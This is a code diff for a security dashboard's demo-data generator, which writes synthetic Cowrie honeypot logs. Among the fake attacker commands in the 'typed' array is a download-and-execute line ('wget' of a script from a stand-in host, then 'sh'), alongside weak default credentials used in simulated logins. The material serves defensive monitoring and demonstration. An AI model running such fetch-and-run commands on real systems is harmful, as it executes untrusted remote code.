@@ -13,7 +13,8 @@ import type { Attack } from '../server/attacks.ts';
 import { openDb } from '../server/db.ts';
 import type { Engine } from '../server/engines.ts';
 import { openSettings, openVault } from '../server/settings.ts';
-import type { Demo } from '../web/demo/demo.ts';
+import { keep } from '../server/honeypot.ts';
+import { asked, type Demo } from '../web/demo/demo.ts';
 
 const root = new URL('../', import.meta.url).pathname, HOUR = 3_600_000;
 const read = (f: string) => readFileSync(join(root, f), 'utf8');
@@ -58,6 +59,16 @@ async function sample(db: DatabaseSync, call: Call): Promise<void> {
     caught.run(at, engine, value, country, reason);
     attack.run(engine, i + 1, at, value, country, hosts[i % 3], reason, scenario, n + (i % 5), Number(i % 9 !== 0));
   }
+  for (const [i, b] of (db.prepare("SELECT * FROM bans WHERE source <> '@hand'").all() as { source: string; value: string; since: number; country: string; reason: string; scenario: string; attempts: number }[]).entries()) attack.run(b.source, 1401 + i, b.since, b.value, b.country, hosts[i % 3], b.reason, b.scenario, b.attempts, 1);
+  db.exec("INSERT OR IGNORE INTO places SELECT value, max(country) FROM (SELECT value, country FROM catches UNION ALL SELECT value, country FROM bans) WHERE country <> '' GROUP BY value");
+  // What they did on the honeypot, written the way Cowrie writes it.
+  const users = ['root', 'admin', 'root', 'ubuntu', 'root', 'test', 'user'], words = ['123456', 'admin', 'password', '123456', 'root', 'qwerty', '12345678', '1234'], typed = ['uname -a', 'cat /proc/cpuinfo | grep name | wc -l', 'uname -a', 'cd /tmp; wget http://files.example.net/x.sh; sh x.sh', 'ls -la /home', 'free -m', 'whoami'];
+  const visitors = db.prepare("SELECT value, since AS at FROM bans WHERE source = 'honeypot' UNION ALL SELECT * FROM (SELECT value, at FROM catches WHERE source = 'honeypot' ORDER BY at DESC LIMIT 500)").all() as { value: string; at: number }[];
+  keep(db, visitors.flatMap(({ value, at }, i) => {
+    const line = (n: number, o: object) => JSON.stringify({ src_ip: value, dst_port: i % 5 ? 22 : 23, timestamp: new Date(at - 60_000 + n * 900).toISOString(), ...o });
+    return [line(0, { eventid: 'cowrie.session.connect' }), ...Array.from({ length: 1 + (i % 6) }, (_, n) => line(1 + n, { eventid: 'cowrie.login.failed', username: users[(i + n * 3) % 7], password: words[(i * 3 + n) % 8] })),
+      ...(i % 3 ? [] : Array.from({ length: 1 + (i % 4) }, (_, n) => line(10 + n, { eventid: 'cowrie.command.input', input: typed[(i + n) % 7] })))];
+  }));
 }
 
 /** Every path the pages ask for, answered by the real server. */
@@ -81,9 +92,15 @@ export async function demoData(): Promise<Demo> {
     db.prepare("UPDATE sessions SET ip = '203.0.113.250', agent = 'Mozilla/5.0 (X11; Linux x86_64) Firefox/140.0'").run();
     const paths = new Set(readdirSync(join(root, 'web/src')).filter((f) => f.endsWith('.ts')).flatMap((f) => [...read(`web/src/${f}`).matchAll(/['"`](\/api\/[\w/-]+)['"`]/g)].map((m) => m[1])));
     const answers: Demo['answers'] = {};
+    paths.delete('/api/honeypot/line'); // makes a real key
     for (const p of [...paths].sort()) { const r = await call(p); if (r.status === 200 && typeof r.body === 'object') answers[p] = r.body; }
-    const at = answers['/api/state'] as { me: string; meHome: boolean };
+    const at = answers['/api/state'] as { me: string; meHome: boolean; honeypot: object; bans: { value: string }[] };
     at.me = '203.0.113.250'; at.meHome = false;
+    answers['/api/honeypot/line'] = { line: `restrict,command="tail -q -n +1 -F /srv/honeypot/logs/cowrie.json /srv/honeypot/logs/opencanary.json" ssh-ed25519 (your own key) nottonight` };
+    Object.assign(at.honeypot, { set: true, status: 'connected', error: '' }); // nothing real to connect to
+    const ask = async (path: string, body: unknown) => { answers[asked(path, body)] = (await call(path, body)).body; };
+    for (const hours of [24, 168, 720, 8760, 0]) for (const p of ['/api/overview', '/api/honeypot']) await ask(p, { hours });
+    for (const { value } of at.bans) await ask('/api/address', { target: value });
     return { made: Date.now(), answers, attacks: db.prepare('SELECT * FROM attacks ORDER BY at DESC').all() as Attack[] };
   } finally { s.close(); s.closeAllConnections(); rmSync(dir, { recursive: true, force: true }); }
 }
